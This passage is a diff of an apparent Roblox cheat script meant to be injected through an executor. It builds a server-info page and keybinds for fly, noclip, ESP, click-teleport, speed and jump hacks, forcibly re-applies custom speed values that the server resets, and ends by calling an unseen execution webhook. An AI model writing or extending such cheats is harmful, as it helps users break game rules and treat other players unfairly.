+	vcNote.BackgroundTransparency = 1
+	vcNote.Text = "Note: Nyalakan voice sebelum inject script ini"
+	vcNote.TextColor3 = THEME.TextSub
+	vcNote.Font = Enum.Font.Gotham
+	vcNote.TextSize = 10
+	vcNote.TextWrapped = true
+	vcNote.TextXAlignment = Enum.TextXAlignment.Left
+	vcNote.Parent = cardScripts
+
+	-- ==========================================
+	-- HALAMAN 4: INFO
+	-- ==========================================
+	local infoLeft, infoRight = createTwoColumnPage("Info")
+
+	local cardServerDetails = createCard(infoLeft, 1, "Server Details")
+
+	local function addInfoField(card, order, titleText, initialValue)
+		local box = Instance.new("Frame")
+		box.LayoutOrder = order
+		box.Size = UDim2.new(1, 0, 0, 34)
+		box.BackgroundTransparency = 1
+		box.Parent = card
+
+		local lbl = Instance.new("TextLabel")
+		lbl.Size = UDim2.new(1, 0, 0, 14)
+		lbl.BackgroundTransparency = 1
+		lbl.Text = titleText
+		lbl.TextColor3 = THEME.TextSection
+		lbl.Font = Enum.Font.GothamBold
+		lbl.TextSize = 10
+		lbl.TextXAlignment = Enum.TextXAlignment.Left
+		lbl.Parent = box
+
+		local val = Instance.new("TextLabel")
+		val.Size = UDim2.new(1, 0, 0, 18)
+		val.Position = UDim2.new(0, 0, 0, 15)
+		val.BackgroundTransparency = 1
+		val.Text = initialValue
+		val.TextColor3 = THEME.TextMain
+		val.Font = Enum.Font.GothamMedium
+		val.TextSize = 11
+		val.TextTruncate = Enum.TextTruncate.AtEnd
+		val.TextXAlignment = Enum.TextXAlignment.Left
+		val.Parent = box
+
+		registerSearch("Info", box, titleText .. " " .. initialValue)
+		return val
+	end
+
+	local serverNameVal = addInfoField(cardServerDetails, 1, "Nama Server", "Memuat nama server...")
+	local jobIdText = (#tostring(game.JobId) > 0) and tostring(game.JobId) or "Private / Studio Server"
+	addInfoField(cardServerDetails, 2, "ID Server (JobId)", jobIdText)
+	addInfoField(cardServerDetails, 3, "Place ID", tostring(game.PlaceId))
+	UIRefs.PlayerCountVal = addInfoField(cardServerDetails, 4, "Players Online", tostring(#Players:GetPlayers()) .. " / " .. tostring(Players.MaxPlayers))
+
+	task.spawn(function()
+		local ok, info = pcall(function()
+			return MarketplaceService:GetProductInfo(game.PlaceId)
+		end)
+		if ok and info and info.Name then
+			serverNameVal.Text = info.Name
+		else
+			serverNameVal.Text = "Roblox Experience"
+		end
+	end)
+
+	local cardServerActions = createCard(infoRight, 1, "Quick Actions")
+
+	local copyJobBtn = Instance.new("TextButton")
+	copyJobBtn.LayoutOrder = 1
+	copyJobBtn.Size = UDim2.new(1, 0, 0, 28)
+	copyJobBtn.BackgroundColor3 = THEME.BtnAction
+	copyJobBtn.TextColor3 = THEME.TextMain
+	copyJobBtn.Font = Enum.Font.GothamBold
+	copyJobBtn.TextSize = 11
+	copyJobBtn.Text = "Copy ID Server"
+	copyJobBtn.Parent = cardServerActions
+	addCorner(copyJobBtn, 8)
+	addStroke(copyJobBtn, THEME.Stroke, 1)
+
+	copyJobBtn.MouseButton1Click:Connect(function()
+		local copied = copyToClipboard(jobIdText)
+		copyJobBtn.Text = copied and "ID Server Copied!" or "Clipboard Unsupported"
+		task.delay(1.5, function()
+			if copyJobBtn then
+				copyJobBtn.Text = "Copy ID Server"
+			end
+		end)
+	end)
+	registerSearch("Info", copyJobBtn, "Copy ID Server")
+
+	local copyPlaceBtn = Instance.new("TextButton")
+	copyPlaceBtn.LayoutOrder = 2
+	copyPlaceBtn.Size = UDim2.new(1, 0, 0, 28)
+	copyPlaceBtn.BackgroundColor3 = THEME.BtnAction
+	copyPlaceBtn.TextColor3 = THEME.TextMain
+	copyPlaceBtn.Font = Enum.Font.GothamBold
+	copyPlaceBtn.TextSize = 11
+	copyPlaceBtn.Text = "Copy Place ID"
+	copyPlaceBtn.Parent = cardServerActions
+	addCorner(copyPlaceBtn, 8)
+	addStroke(copyPlaceBtn, THEME.Stroke, 1)
+
+	copyPlaceBtn.MouseButton1Click:Connect(function()
+		local copied = copyToClipboard(tostring(game.PlaceId))
+		copyPlaceBtn.Text = copied and "Place ID Copied!" or "Clipboard Unsupported"
+		task.delay(1.5, function()
+			if copyPlaceBtn then
+				copyPlaceBtn.Text = "Copy Place ID"
+			end
+		end)
+	end)
+	registerSearch("Info", copyPlaceBtn, "Copy Place ID")
+
+	switchTab("Movement")
+	applyMenuTransparency(Config.Menu.Transparency)
+	refreshGUIState(true)
+	updateWindowVisibility()
+end
+
+UserInputService.InputBegan:Connect(function(input, gameProcessed)
+	if listeningKeybindAction then
+		if input.UserInputType == Enum.UserInputType.Keyboard then
+			if input.KeyCode == Enum.KeyCode.Escape then
+				listeningKeybindAction = nil
+				refreshGUIState()
+				return
+			end
+			if input.KeyCode == Enum.KeyCode.Backspace or input.KeyCode == Enum.KeyCode.Delete then
+				Config.Keybinds[listeningKeybindAction] = nil
+				listeningKeybindAction = nil
+				refreshGUIState()
+				autoSaveKeybinds()
+				return
+			end
+			if input.KeyCode ~= Enum.KeyCode.Unknown then
+				Config.Keybinds[listeningKeybindAction] = input.KeyCode
+				listeningKeybindAction = nil
+				refreshGUIState()
+				autoSaveKeybinds()
+			end
+		end
+		return
+	end
+
+	if isCommandBarOpen and input.UserInputType == Enum.UserInputType.Keyboard and input.KeyCode == Enum.KeyCode.Escape then
+		setCommandBarOpen(false)
+		return
+	end
+
+	if Config.Freecam.Enabled and input.UserInputType == Enum.UserInputType.MouseButton2 then
+		isRotatingFreecam = true
+		UserInputService.MouseBehavior = Enum.MouseBehavior.LockCurrentPosition
+		return
+	end
+
+	if gameProcessed or isUserTyping() then
+		return
+	end
+
+	if Config.Keybinds.CommandBar and input.KeyCode == Config.Keybinds.CommandBar then
+		setCommandBarOpen(not isCommandBarOpen)
+	elseif not IS_MOBILE and Config.Keybinds.HideGUI and input.KeyCode == Config.Keybinds.HideGUI then
+		togglePcHideMenu()
+	elseif Config.Keybinds.HideGUIsV1 and input.KeyCode == Config.Keybinds.HideGUIsV1 then
+		setHideGUIsMode(Config.HideGUIs.Mode == "V1" and "None" or "V1")
+	elseif Config.Keybinds.HideGUIsV2 and input.KeyCode == Config.Keybinds.HideGUIsV2 then
+		setHideGUIsMode(Config.HideGUIs.Mode == "V2" and "None" or "V2")
+	elseif Config.Keybinds.Rejoin and input.KeyCode == Config.Keybinds.Rejoin then
+		triggerRejoin()
+	elseif Config.Keybinds.Freecam and input.KeyCode == Config.Keybinds.Freecam then
+		setFreecam(not Config.Freecam.Enabled)
+	elseif Config.Keybinds.ClickTP and input.KeyCode == Config.Keybinds.ClickTP then
+		Config.ClickTP.HoldingKey = true
+		refreshGUIState()
+	elseif Config.Keybinds.NoClip and input.KeyCode == Config.Keybinds.NoClip then
+		setNoClip(not Config.NoClip.Enabled)
+	elseif Config.Keybinds.ESP and input.KeyCode == Config.Keybinds.ESP then
+		setESP(not Config.ESP.Enabled)
+	elseif Config.Keybinds.Fly and input.KeyCode == Config.Keybinds.Fly then
+		setFly(not Config.Fly.Enabled)
+	elseif Config.Keybinds.WalkSpeed and input.KeyCode == Config.Keybinds.WalkSpeed then
+		setWalkSpeedEnabled(not Config.Movement.WalkSpeedEnabled)
+	elseif Config.Keybinds.JumpPower and input.KeyCode == Config.Keybinds.JumpPower then
+		setJumpPowerEnabled(not Config.Movement.JumpPowerEnabled)
+	elseif input.UserInputType == Enum.UserInputType.MouseButton1 and isClickTPActive() then
+		performClickTP()
+	end
+end)
+
+UserInputService.InputEnded:Connect(function(input)
+	if input.UserInputType == Enum.UserInputType.MouseButton2 then
+		isRotatingFreecam = false
+		UserInputService.MouseBehavior = Enum.MouseBehavior.Default
+	end
+
+	if Config.Keybinds.ClickTP and input.KeyCode == Config.Keybinds.ClickTP then
+		Config.ClickTP.HoldingKey = false
+		refreshGUIState()
+	end
+end)
+
+UserInputService.InputChanged:Connect(function(input)
+	if Config.Freecam.Enabled and isRotatingFreecam and input.UserInputType == Enum.UserInputType.MouseMovement then
+		local delta = input.Delta
+		freecamTargetYaw -= math.rad(delta.X * Config.Freecam.Sensitivity)
+		freecamTargetPitch = math.clamp(
+			freecamTargetPitch - math.rad(delta.Y * Config.Freecam.Sensitivity),
+			math.rad(-85),
+			math.rad(85)
+		)
+	end
+end)
+
+local function bindCharacterWalkAndJump(char)
+	if not char then return end
+	local hum = char:WaitForChild("Humanoid", 5)
+	if not hum then return end
+
+	serverOriginalWalkSpeed = hum.WalkSpeed
+	serverOriginalJumpPower = hum.JumpPower
+	pcall(function()
+		serverOriginalUseJumpPower = hum.UseJumpPower
+	end)
+
+	if Config.Movement.WalkSpeedEnabled then
+		applyWalkSpeedToChar(Config.Movement.WalkSpeed)
+	end
+	if Config.Movement.JumpPowerEnabled then
+		applyJumpPowerToChar(Config.Movement.JumpPower)
+	end
+
+	hum:GetPropertyChangedSignal("WalkSpeed"):Connect(function()
+		if isApplyingCustomStat or Config.Freecam.Enabled then return end
+		if Config.Movement.WalkSpeedEnabled then
+			if hum.WalkSpeed ~= Config.Movement.WalkSpeed then
+				isApplyingCustomStat = true
+				hum.WalkSpeed = Config.Movement.WalkSpeed
+				isApplyingCustomStat = false
+			end
+		else
+			serverOriginalWalkSpeed = hum.WalkSpeed
+		end
+	end)
+
+	hum:GetPropertyChangedSignal("JumpPower"):Connect(function()
+		if isApplyingCustomStat or Config.Freecam.Enabled then return end
+		if Config.Movement.JumpPowerEnabled then
+			if hum.JumpPower ~= Config.Movement.JumpPower then
+				isApplyingCustomStat = true
+				pcall(function()
+					hum.UseJumpPower = true
+				end)
+				hum.JumpPower = Config.Movement.JumpPower
+				isApplyingCustomStat = false
+			end
+		else
+			serverOriginalJumpPower = hum.JumpPower
+		end
+	end)
+end
+
+if player.Character then
+	task.spawn(bindCharacterWalkAndJump, player.Character)
+end
+
+player.CharacterAdded:Connect(function(char)
+	task.wait(0.2)
+	bindCharacterWalkAndJump(char)
+	if Config.Fly.Enabled then
+		startFly()
+	end
+	if Config.Freecam.Enabled then
+		setFreecam(false)
+	end
+	if Config.Spectate.TargetPlayer then
+		spectatePlayer(Config.Spectate.TargetPlayer)
+	end
+end)
+
+loadConfigFromExecutor()
+createGUI()
+sendExecutionWebhook()
